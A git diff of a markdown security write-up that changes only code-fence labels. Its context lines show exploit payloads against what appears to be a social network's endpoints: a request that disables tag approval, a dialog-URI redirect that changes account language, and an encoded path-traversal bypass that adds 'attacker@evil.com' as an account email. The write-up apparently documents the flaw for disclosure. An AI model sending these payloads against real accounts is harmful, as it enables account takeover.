@@ -35,7 +35,7 @@ request.
    client-side whitelist)
 3. Configure form/flow to POST to sensitive endpoint:
 
-   ```
+   ```text
    Endpoint: /ajax/settings/timeline/review.php
    Body: tag_approval_enabled=0
    Final URL: /ajax/settings/timeline/review.php?tag_approval_enabled=0&__a=1
@@ -58,7 +58,7 @@ token.
 
 **Exploitation:**
 
-```
+```text
 # Language change (PoC)
 /ads/manage/home/?show_dialog_uri=/ajax/settings/account/language.php?new_language=fa_IR
 
@@ -77,7 +77,7 @@ token.
 If fix restricts parameter to specific path prefix (e.g.,
 `/ads/manage/error/graydisabled/?`):
 
-```
+```text
 /ads/manage/home/?account_id&show_dialog_uri=%2Fads%2Fmanage%2Ferror%2Fgraydisabled%2F%253F%2F..%2F..%2F..%2F..%2F..%2Fsettings%2Femail%2Fadd%2Fsubmit%2F%3Fnew_email%3Dattacker%40evil.com
 ```
 
